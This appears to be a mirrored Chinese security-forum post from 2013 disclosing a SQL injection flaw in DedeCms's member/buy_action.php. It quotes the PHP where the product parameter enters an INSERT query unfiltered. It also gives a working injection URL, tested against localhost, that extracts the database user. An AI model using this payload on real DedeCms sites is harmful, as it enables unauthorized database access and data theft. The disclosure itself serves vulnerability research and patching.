@@ -1,0 +1,164 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>DedeCms 会员中心注入漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>DedeCms 会员中心注入漏洞</h1>
+
+<div class="meta">
+
+作者：Anonymous
+
+<br>
+
+发布时间：2013-11-06 21:13:58
+
+<br>
+
+浏览：12668
+
+&nbsp;&nbsp;
+
+评论：114
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">DedeCms 会员中心注入漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-11-06 21:13:58</span>
+<span class="meta_comments"><a href="articles-24779.html#comments">114</a></span>
+                        <span class="meta_author"><a href="members-profile-888.html" title="Anonymous" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Anonymous</a></span>
+                        <span class="meta_eyes">12668</span>
+                        <span class="meta_thumbs_up">2</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><div id="code0"><pre><code class="php">member/buy_action.php<br>
+require_once(dirname(__FILE__)."/config.php");<br>
+CheckRank(0,0);<br>
+$menutype = 'mydede';<br>
+$menutype_son = 'op';<br>
+require_once DEDEINC.'/dedetemplate.class.php';<br>
+<br>
+$product = isset($product) ? trim($product) : '';<br>
+$mid = $cfg_ml-&gt;M_ID;<br>
+$ptype = '';<br>
+$pname = '';<br>
+$price = '';<br>
+$mtime = time();<br>
+省略XX行<br>
+if(empty($product))<br>
+{<br>
+&nbsp; &nbsp; ShowMsg("请选择一个产品!", 'javascript:;');<br>
+&nbsp; &nbsp; exit();<br>
+}<br>
+省略xxx行<br>
+=if(!isset($paytype))<br>
+{&nbsp; &nbsp; <br>
+&nbsp; &nbsp; $inquery = "INSERT INTO #@__member_operation(`buyid` , `pname` , `product` , `money` , `mtime` , `pid` , `mid` , `sta` ,`oldinfo`)<br>
+&nbsp; &nbsp;VALUES ('$buyid', '$pname', '$product' , '$price' , '$mtime' , '$pid' , '$mid' , '0' , '$ptype');//product没有过滤<br>
+&nbsp; &nbsp; ";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo&nbsp;&nbsp;$inquery."&lt;br&gt;" ;</code></pre></div>测试方法<br>
+注册用户之后验证邮箱完了之后 打开<br>
+127.0.0.1/dedecms/member/buy_action.php?product=1',1,2,3,4,5,@`'`),((select user()),(select 1),'4<br>
+然后在<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fdedecms%2Fmember%2Foperation.php" target="_blank">http://127.0.0.1/dedecms/member/operation.php</a><br>
+就可以查看到返回信息了<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1311/13110621130adb97c67a424858.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1311/13110621130adb97c67a424858.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/08/88_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-888.html"><span>Anonymous</span></a><span class="posts">0篇文章</span><span class="posts">0篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">We are Anonymous!</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
